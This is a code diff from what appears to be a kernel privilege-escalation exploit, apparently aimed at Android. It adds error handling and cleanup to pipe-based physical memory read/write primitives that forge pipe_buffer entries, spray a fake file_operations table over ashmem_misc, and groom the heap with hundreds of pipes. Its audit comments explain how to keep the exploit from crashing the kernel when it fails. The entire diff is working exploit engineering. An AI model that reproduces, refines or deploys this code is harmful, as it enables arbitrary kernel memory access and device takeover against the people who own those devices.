@@ -112,9 +112,35 @@ void resize_pipe_slots(int pipefd[2], size_t slots) {
   }
 }
 
-void make_pipe_object(int pipefd[2]) {
-  SYSCHK(pipe(pipefd));
+/*
+ * AUDIT P-9 (round 6, 2026-12-12): was
+ *
+ *     SYSCHK(pipe(pipefd));            // = pr_error() -> exit(-1)
+ *     resize_pipe_slots(pipefd, 2);
+ *
+ * This is called by prepare_pipe_buffer_page(), i.e. with *ashmem_misc.fops
+ * already pointing at the sprayed page (install_pipe_physrw <- try_cfi_stage).
+ * EMFILE/ENFILE is a plausible condition here: PIPE_DRAIN + PIPE_RECLAIM (480)
+ * pipes take 960 fds on top of the memfds the groom keeps open, so exiting on a
+ * failed pipe() skipped try_cfi_stage()'s `fail:` restore and left a dangling
+ * file_operations table.
+ *
+ * Return 0 on success / -1 on failure (the caller cleans up and returns
+ * (uintptr_t)-1, which its callers honour). Both slots are set to -1 first so a
+ * later close pass can never touch a stale or uninitialised descriptor.
+ */
+int make_pipe_object(int pipefd[2]) {
+  pipefd[0] = -1;
+  pipefd[1] = -1;
+  if (pipe(pipefd) != 0) {
+    pr_warning("make_pipe_object: pipe() failed errno=%d\n", errno);
+    fsync(STDERR_FILENO);
+    pipefd[0] = -1;
+    pipefd[1] = -1;
+    return -1;
+  }
   resize_pipe_slots(pipefd, 2);
+  return 0;
 }
 
 void alloc_pipe_object(int pipefd[2]) {
@@ -278,15 +304,88 @@ uintptr_t prepare_pipe_buffer_page_child(void) {
   return base;
 }
 
-uintptr_t prepare_pipe_buffer_page(void) {
-  /* PIPE_SHAPE_ROUNDS != 0 block removed: was always dead (rounds=0) */
+/*
+ * AUDIT P-9 (round 6, 2026-12-12): close every pipe object recorded in
+ * pipe_fds_drain/pipe_fds_reclaim and mark the slots "not open" (-1).
+ *
+ * The -1 guard matters: the two arrays are static (zero-initialised), so a
+ * close pass that ran before all slots were filled would otherwise close fd 0
+ * (stdin). Guards also make a repeated close pass a harmless no-op instead of
+ * an EBADF storm or, worse, a double close of a re-used descriptor.
+ */
+static void close_pipe_objects(void) {
   for (size_t i = 0; i < PIPE_DRAIN; i++) {
-    make_pipe_object(pipe_fds_drain[i]);
+    if (pipe_fds_drain[i][0] >= 0) {
+      close(pipe_fds_drain[i][0]);
+      pipe_fds_drain[i][0] = -1;
+    }
+    if (pipe_fds_drain[i][1] >= 0) {
+      close(pipe_fds_drain[i][1]);
+      pipe_fds_drain[i][1] = -1;
+    }
   }
   for (size_t i = 0; i < PIPE_RECLAIM; i++) {
-    make_pipe_object(pipe_fds_reclaim[i]);
+    if (pipe_fds_reclaim[i][0] >= 0) {
+      close(pipe_fds_reclaim[i][0]);
+      pipe_fds_reclaim[i][0] = -1;
+    }
+    if (pipe_fds_reclaim[i][1] >= 0) {
+      close(pipe_fds_reclaim[i][1]);
+      pipe_fds_reclaim[i][1] = -1;
+    }
+  }
+}
+
+uintptr_t prepare_pipe_buffer_page(void) {
+  /* PIPE_SHAPE_ROUNDS != 0 block removed: was always dead (rounds=0) */
+  /*
+   * AUDIT P-9 (round 6, 2026-12-12): every slot starts as -1 (see
+   * close_pipe_objects()) and pipe_objects_ready is published BEFORE the
+   * allocations, so whichever way this function leaves — including the
+   * make_pipe_object() failure paths below — a later reset_pipe_attempt()
+   * closes exactly the descriptors that were really opened and nothing else.
+   *
+   * Note this keeps the old behaviour on re-entry without a preceding
+   * reset_pipe_attempt(): the bookkeeping is overwritten, exactly as the old
+   * `pipe(pipefd)` overwrote it, so no NEW leak is introduced here. The retry
+   * loop in fops.c always calls reset_pipe_attempt() first.
+   */
+  for (size_t i = 0; i < PIPE_DRAIN; i++) {
+    pipe_fds_drain[i][0] = -1;
+    pipe_fds_drain[i][1] = -1;
+  }
+  for (size_t i = 0; i < PIPE_RECLAIM; i++) {
+    pipe_fds_reclaim[i][0] = -1;
+    pipe_fds_reclaim[i][1] = -1;
   }
   pipe_objects_ready = 1;
+
+  for (size_t i = 0; i < PIPE_DRAIN; i++) {
+    if (make_pipe_object(pipe_fds_drain[i]) != 0) {
+      /*
+       * AUDIT P-9 (round 6): a failed pipe() here (EMFILE/ENFILE with 480
+       * pipes + the memfds of the groom) used to SYSCHK() -> exit(-1) while
+       * *ashmem_misc.fops was the fake table. Release what we opened and hand
+       * the documented (uintptr_t)-1 back to the caller instead.
+       */
+      pr_warning("phys step: drain pipe %zu/%d create failed errno=%d — "
+                 "releasing %d pipe(s) created so far and returning failure\n",
+                 i, (int)PIPE_DRAIN, errno, (int)i);
+      fsync(STDERR_FILENO);
+      close_pipe_objects();
+      return (uintptr_t)-1;
+    }
+  }
+  for (size_t i = 0; i < PIPE_RECLAIM; i++) {
+    if (make_pipe_object(pipe_fds_reclaim[i]) != 0) {
+      pr_warning("phys step: reclaim pipe %zu/%d create failed errno=%d — "
+                 "releasing the pipe objects and returning failure\n",
+                 i, (int)PIPE_RECLAIM, errno);
+      fsync(STDERR_FILENO);
+      close_pipe_objects();
+      return (uintptr_t)-1;
+    }
+  }
 
   /*
    * AUDIT P-4/P-5 (round 4, 2026-12-12): this function used SYSCHK() for
@@ -394,14 +493,14 @@ void reset_pipe_attempt(void) {
   }
 
   if (pipe_objects_ready) {
-    for (size_t i = 0; i < PIPE_DRAIN; i++) {
-      close(pipe_fds_drain[i][0]);
-      close(pipe_fds_drain[i][1]);
-    }
-    for (size_t i = 0; i < PIPE_RECLAIM; i++) {
-      close(pipe_fds_reclaim[i][0]);
-      close(pipe_fds_reclaim[i][1]);
-    }
+    /*
+     * AUDIT P-9 (round 6, 2026-12-12): the arrays may be partially filled when
+     * prepare_pipe_buffer_page() failed on a pipe() and returned -1 early.
+     * close_pipe_objects() closes only the descriptors that were really opened
+     * (slots are initialised to -1) and marks them closed, so this pass can
+     * never close stdin or an uninitialised fd, and running it twice is safe.
+     */
+    close_pipe_objects();
     pipe_objects_ready = 0;
   }
 
@@ -723,8 +822,31 @@ int pipe_phys_read(
   pb.flags = PIPE_BUF_FLAG_CAN_MERGE;
   pb.private = 0;
 
+  /*
+   * AUDIT P-10 (round 6, 2026-12-12): this was a bare `return 0`.
+   *
+   * A SHORT write here is realistic, not theoretical: configfs_write_once()
+   * arms a 2s SIGALRM so a hung pread/pwrite cannot wedge the exploit, and an
+   * EINTR mid-copy leaves the 40-byte pipe_buffer PARTIALLY written — possibly
+   * the new page/len with the OLD ops. The caller's retry then calls
+   * reset_pipe_attempt(), which closes all 480 pipes; releasing a slot that
+   * pairs our forged page with anon_pipe_buf_ops runs
+   * anon_pipe_buf_release() -> put_page() on a page this pipe never
+   * referenced. Restore the saved slot first, exactly like the TIMEOUT and
+   * normal-return paths below (pipe_restore_slot re-reads, memcmps, and parks
+   * the process if it cannot put the slot back).
+   */
   if (kernel_write_data(fd, buf_addr, &pb, sizeof(pb)) !=
       (ssize_t)sizeof(pb)) {
+    pr_warning("pipe_phys_read: forge write short/failed buf=%016llx "
+               "target=%016llx errno=%d — restoring the pipe_buffer slot\n",
+               (unsigned long long)buf_addr,
+               (unsigned long long)direct_addr, errno);
+    fsync(STDERR_FILENO);
+    if (!pipe_restore_slot(fd, buf_addr, &saved,
+                           "pipe_phys_read forge short write")) {
+      return 0;
+    }
     return 0;
   }
 
@@ -814,8 +936,25 @@ int pipe_phys_write(
   pb.flags = PIPE_BUF_FLAG_CAN_MERGE;
   pb.private = 0;
 
+  /*
+   * AUDIT P-10 (round 6, 2026-12-12): bare `return 0` here left a PARTIALLY
+   * forged pipe_buffer installed when configfs_write_once() came back short
+   * (its 2s SIGALRM can interrupt the copy with EINTR), e.g. the new page with
+   * the old ops. reset_pipe_attempt() then closes all 480 pipes and
+   * anon_pipe_buf_release() -> put_page()s a page the pipe never referenced.
+   * Restore before returning, same as the TIMEOUT and normal paths below.
+   */
   if (kernel_write_data(fd, buf_addr, &pb, sizeof(pb)) !=
       (ssize_t)sizeof(pb)) {
+    pr_warning("pipe_phys_write: forge write short/failed buf=%016llx "
+               "target=%016llx errno=%d — restoring the pipe_buffer slot\n",
+               (unsigned long long)buf_addr,
+               (unsigned long long)direct_addr, errno);
+    fsync(STDERR_FILENO);
+    if (!pipe_restore_slot(fd, buf_addr, &saved,
+                           "pipe_phys_write forge short write")) {
+      return 0;
+    }
     return 0;
   }
 
